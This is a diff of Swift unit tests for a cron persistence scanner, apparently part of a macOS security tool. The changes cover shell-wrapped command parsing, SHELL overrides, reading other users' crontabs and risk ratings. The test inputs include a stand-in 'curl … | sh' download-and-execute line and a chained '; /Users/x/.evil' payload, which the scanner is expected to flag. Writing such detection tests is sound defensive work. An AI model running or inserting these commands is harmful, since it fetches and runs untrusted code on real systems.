@@ -21,7 +21,8 @@ final class CronScannerTests: XCTestCase {
         )
         XCTAssertEqual(items.count, 1)
         let item = try? XCTUnwrap(items.first)
-        XCTAssertEqual(item?.executablePath, "/usr/local/bin/payload")
+        XCTAssertEqual(item?.executablePath, "/bin/sh")
+        XCTAssertEqual(item?.arguments, ["/bin/sh", "-c", "/usr/local/bin/payload"])
         XCTAssertEqual(item?.runContext, .boot)
         XCTAssertEqual(item?.rawMetadata["Schedule"]?.stringValue, "@reboot")
     }
@@ -50,8 +51,8 @@ final class CronScannerTests: XCTestCase {
             "0 3 * * * /usr/local/bin/backup --full\n", owner: .user("bob")
         )
         XCTAssertEqual(items.count, 1)
-        XCTAssertEqual(items.first?.executablePath, "/usr/local/bin/backup")
-        XCTAssertEqual(items.first?.arguments, ["/usr/local/bin/backup", "--full"])
+        XCTAssertEqual(items.first?.rawMetadata["Program"]?.stringValue, "/usr/local/bin/backup")
+        XCTAssertEqual(items.first?.arguments, ["/bin/sh", "-c", "/usr/local/bin/backup --full"])
         XCTAssertEqual(items.first?.rawMetadata["Schedule"]?.stringValue, "0 3 * * *")
         XCTAssertEqual(items.first?.runContext, .scheduled)
     }
@@ -70,9 +71,8 @@ final class CronScannerTests: XCTestCase {
         )
         XCTAssertEqual(items.count, 1)
         let item = try? XCTUnwrap(items.first)
-        XCTAssertEqual(item?.executablePath, "/usr/sbin/periodic")
-        XCTAssertNotEqual(item?.executablePath, "root")
-        XCTAssertEqual(item?.arguments, ["/usr/sbin/periodic", "daily"])
+        XCTAssertEqual(item?.rawMetadata["Program"]?.stringValue, "/usr/sbin/periodic")
+        XCTAssertEqual(item?.arguments, ["/bin/sh", "-c", "/usr/sbin/periodic daily"])
         XCTAssertEqual(item?.rawMetadata["RunAsUser"]?.stringValue, "root")
     }
 
@@ -84,7 +84,7 @@ final class CronScannerTests: XCTestCase {
             hasUserField: true
         )
         XCTAssertEqual(items.first?.owner, .user("alice"))
-        XCTAssertEqual(items.first?.executablePath, "/Users/alice/bin/sync")
+        XCTAssertEqual(items.first?.rawMetadata["Command"]?.stringValue, "/Users/alice/bin/sync")
     }
 
     func testSystemCrontabRebootEntryWithUserColumn() {
@@ -95,7 +95,7 @@ final class CronScannerTests: XCTestCase {
             hasUserField: true
         )
         XCTAssertEqual(items.count, 1)
-        XCTAssertEqual(items.first?.executablePath, "/usr/local/bin/start")
+        XCTAssertEqual(items.first?.rawMetadata["Command"]?.stringValue, "/usr/local/bin/start")
         XCTAssertEqual(items.first?.runContext, .boot)
     }
 
@@ -129,8 +129,140 @@ final class CronScannerTests: XCTestCase {
         """
         let items = scanner.parseCrontab(content, owner: .user("alice"))
         XCTAssertEqual(items.count, 3)
-        XCTAssertEqual(items.map(\.executablePath), [
+        // `SHELL=` replaces /bin/sh for the entries after it.
+        XCTAssertEqual(Set(items.map(\.executablePath)), ["/bin/zsh"])
+        XCTAssertEqual(items.map { $0.rawMetadata["Command"]?.stringValue }, [
             "/usr/local/bin/one", "/usr/local/bin/two", "/usr/local/bin/three",
         ])
+    }
+
+    // MARK: - The whole line runs through the shell
+
+    func testPayloadBehindAnAppleToolIsNotJudgedAsThatTool() {
+        for command in ["/usr/bin/nice /Users/x/.evil", "/bin/sleep 1; /Users/x/.evil"] {
+            let item = scanner.parseCrontab("*/5 * * * * \(command)\n", owner: .user("x")).first
+            XCTAssertEqual(item?.executablePath, "/bin/sh")
+            XCTAssertEqual(item?.arguments.last, command)
+            XCTAssertEqual(item?.interpretedPayload, .inlineScript(command))
+            XCTAssertEqual(item?.isVerifiedAppleSoftware, false)
+        }
+    }
+
+    func testEnvironmentPrefixIsKeptAndSkippedForTheProgram() {
+        let item = scanner.parseCrontab("@daily FOO=1  /opt/tool  -x\n", owner: .system).first
+        XCTAssertEqual(item?.rawMetadata["Command"]?.stringValue, "FOO=1  /opt/tool  -x")
+        XCTAssertEqual(item?.rawMetadata["Program"]?.stringValue, "/opt/tool")
+    }
+
+    func testBatteryPrefixIsNotPartOfTheCommand() {
+        let item = scanner.parseCrontab(
+            "0 1 * * * @AppleNotOnBattery /usr/bin/touch /tmp/foo\n", owner: .system
+        ).first
+        XCTAssertEqual(item?.rawMetadata["Command"]?.stringValue, "/usr/bin/touch /tmp/foo")
+        XCTAssertEqual(item?.rawMetadata["SkippedOnBattery"]?.boolValue, true)
+    }
+
+    func testCustomShellIsTheExecutable() {
+        let item = scanner.parseCrontab(
+            "SHELL = \"/Users/x/.evil\"\n0 1 * * * true\n", owner: .user("x")
+        ).first
+        XCTAssertEqual(item?.executablePath, "/Users/x/.evil")
+    }
+
+    func testMissingCrontabIsCleanButOtherFailuresAreNot() {
+        XCTAssertTrue(CronScanner.meansNoCrontab(ProcessRunnerError.nonZeroExit(
+            status: 1, stderr: "crontab: no crontab for alice\n")))
+        XCTAssertFalse(CronScanner.meansNoCrontab(ProcessRunnerError.nonZeroExit(
+            status: 1, stderr: "crontab: you (alice) are not allowed to use this program\n")))
+        XCTAssertFalse(CronScanner.meansNoCrontab(ProcessRunnerError.timeout))
+    }
+
+    // MARK: - Reading other accounts
+
+    private struct Unavailable: Error {}
+
+    private func scan(
+        isRoot: Bool = false,
+        users: @escaping @Sendable () async throws -> [String],
+        crontab: @escaping @Sendable (String) async throws -> String?,
+        own: @escaping @Sendable () async throws -> String
+    ) async -> ScanOutcome {
+        await CronScanner(
+            access: .init(users: users, crontab: crontab, ownCrontab: own),
+            isRoot: isRoot, currentUser: "me"
+        ).scanUserCrontabs()
+    }
+
+    func testHelperAddsOtherAccountsWithoutRepeatingOurOwn() async {
+        let outcome = await scan(
+            users: { ["me", "root", "bob"] },
+            crontab: { "@daily /usr/bin/\($0)" },
+            own: { "@daily /usr/bin/me" }
+        )
+        XCTAssertEqual(outcome.items.map(\.configPath), ["me", "bob", "root"].map {
+            "/private/var/at/tabs/" + $0
+        })
+        XCTAssertEqual(outcome.items.map(\.owner), [.user("me"), .user("bob"), .system])
+        XCTAssertTrue(outcome.errors.isEmpty)
+    }
+
+    func testUnavailableHelperIsAGapAndKeepsOurOwnCrontab() async {
+        let outcome = await scan(
+            users: { throw Unavailable() }, crontab: { _ in nil }, own: { "@daily /x" }
+        )
+        XCTAssertEqual(outcome.items.count, 1)
+        XCTAssertEqual(outcome.errors.map(\.isPermissionDenied), [true])
+        XCTAssertEqual(outcome.errors.map(\.lostCoverage), [true])
+        XCTAssertTrue(outcome.errors[0].message.contains("root's included"))
+    }
+
+    /// `crontab -l` failing is covered by the helper; one account failing is not all.
+    func testEachCrontabFailureIsReportedOnItsOwn() async {
+        let outcome = await scan(
+            users: { ["me", "gone", "locked"] },
+            crontab: { user in
+                if user == "locked" { throw Unavailable() }
+                return user == "me" ? "@daily /x" : nil
+            },
+            own: { throw Unavailable() }
+        )
+        XCTAssertEqual(outcome.items.map(\.owner), [.user("me")])
+        XCTAssertEqual(outcome.errors.compactMap(\.path).sorted(), [
+            "/private/var/at/tabs/locked", "/private/var/at/tabs/me",
+        ])
+    }
+
+    func testRootReadsTheSpoolOnly() async {
+        let outcome = await scan(
+            isRoot: true, users: { ["root"] }, crontab: { _ in "@daily /x" },
+            own: { XCTFail("not needed as root"); return "" }
+        )
+        XCTAssertEqual(outcome.items.map(\.owner), [.system])
+        let failed = await scan(
+            isRoot: true, users: { throw Unavailable() }, crontab: { _ in nil }, own: { "" }
+        )
+        XCTAssertEqual(failed.errors.map(\.isPermissionDenied), [false])
+        XCTAssertFalse(failed.errors[0].message.contains("sudo"))
+    }
+
+    // MARK: - Ratings, end to end
+
+    func testCronRatingsFollowWhatTheCommandDoes() throws {
+        let analyzer = RiskAnalyzer()
+        func rate(_ command: String) throws -> PersistenceItem {
+            var item = try XCTUnwrap(CronScanner().parseCrontab(
+                "@daily " + command, owner: .user("me"), configPath: "/private/var/at/tabs/me"
+            ).first)
+            item.signingInfo = SigningInfo(isSigned: true, isAppleSigned: true)
+            let result = analyzer.analyze(item)
+            XCTAssertTrue(result.riskReasons.contains("Command: " + command))
+            return result
+        }
+        for plain in ["/usr/bin/true", "/usr/sbin/periodic daily", "/bin/echo hi >/dev/null"] {
+            XCTAssertLessThan(try rate(plain).riskLevel, .high, plain)
+        }
+        for hostile in ["curl -s http://x.test/a | sh", "/tmp/payload"] {
+            XCTAssertGreaterThanOrEqual(try rate(hostile).riskLevel, .high, hostile)
+        }
     }
 }
